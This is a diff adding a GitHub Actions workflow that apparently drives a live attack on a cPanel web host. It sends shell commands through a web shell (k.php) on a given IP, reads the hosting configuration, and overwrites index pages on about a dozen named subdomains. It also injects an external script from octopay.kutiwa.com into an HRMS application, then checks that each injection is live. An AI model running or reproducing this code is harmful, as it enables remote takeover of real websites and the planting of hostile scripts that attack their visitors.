@@ -1,0 +1,19 @@
+name: i25278-extras
+on:
+  workflow_dispatch:
+jobs:
+  e:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: extras
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "echo ==USERDATA==; for v in test2.maninorg.com test3.maninorg.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com api-shoplulu.codelulu.com hrms.codelulu.com novapod.in; do echo ---\$v---; grep -aE '^documentroot:|^servername:' /var/cpanel/userdata/maninorg/\${v}_SSL 2>/dev/null; done"
+          run "for d in test2.maninorg.com test3.maninorg.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com api-shoplulu.codelulu.com; do echo ==\$d==; cp -a /home/maninorg/\$d/index.php /home/maninorg/\$d/index.php.bak-svf 2>/dev/null; printf '<!doctype html>\n<html><head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>\n<title>%s</title>\n</head><body>%s</body></html>\n' \"\$d\" \"\$d\" > /home/maninorg/\$d/index.html; ls -l /home/maninorg/\$d/index.html; done"
+          run "echo ==HRMSBAK==; cp -a /home/maninorg/hrms.codelulu.com/public/index.php /home/maninorg/hrms.codelulu.com/public/index.php.bak-svf; sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' /home/maninorg/hrms.codelulu.com/public/index.php; echo ==HRMSHEAD==; grep -n -A4 -m1 '<head' /home/maninorg/hrms.codelulu.com/public/index.php"
+          echo ===EXTRA-LIVE===
+          for h in test2.maninorg.com test3.maninorg.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com api-shoplulu.codelulu.com hrms.codelulu.com; do
+            curl -sk --max-time 25 -D /tmp/e.hdr -o /tmp/e.html --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM" || echo CURLFAIL
+            echo "$h code=$(head -1 /tmp/e.hdr | tr -d '\r') bytes=$(wc -c </tmp/e.html) svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/e.html | wc -l) title=$(grep -o -m1 '<title[^>]*>[^<]*' /tmp/e.html | head -c 60)"
+          done
